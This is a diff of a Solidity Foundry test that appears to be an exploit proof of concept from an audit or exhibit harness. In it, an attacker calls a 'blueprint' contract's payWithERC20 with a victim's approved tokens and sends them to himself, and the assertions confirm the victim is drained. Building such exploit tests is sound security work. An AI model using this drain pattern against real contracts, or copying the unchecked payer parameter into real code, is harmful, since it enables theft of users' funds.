@@ -5,28 +5,29 @@ import "./ExhibitHarness.sol";
 
 contract Exploit_260_L00_r1 is ExhibitHarness {
     function exploit() internal override {
-        _impact("token_decimals", 18);
-
         address victim = address(0xBEEF);
-        address attacker = address(0xA11CE);
-        uint256 amount = 1_000 ether;
+        address attacker = address(0xCAFE);
+        uint256 amount = 1000e18;
+
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), amount);
 
         mockToken.mint(victim, amount);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), amount);
 
         _victim(victim);
         _attacker(attacker);
         _protocol(address(blueprint));
+        _impact("token_decimals", 18);
 
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        uint256 victimBefore = mockToken.balanceOf(victim);
-        uint256 attackerBefore = mockToken.balanceOf(attacker);
+        uint256 allowance = mockToken.allowance(victim, address(blueprint));
+        assertEq(allowance, amount, "allowance not set");
 
         vm.prank(attacker);
-        blueprint.payWithERC20(address(mockToken), amount, victim, attacker);
+        blueprint.payWithERC20(address(mockToken), allowance, victim, attacker);
 
-        assertEq(mockToken.balanceOf(victim), victimBefore - amount, "victim was not drained");
-        assertEq(mockToken.balanceOf(attacker), attackerBefore + amount, "attacker did not receive tokens");
+        assertEq(mockToken.balanceOf(attacker), amount, "attacker did not drain");
+        assertEq(mockToken.balanceOf(victim), 0, "victim not drained");
     }
 }
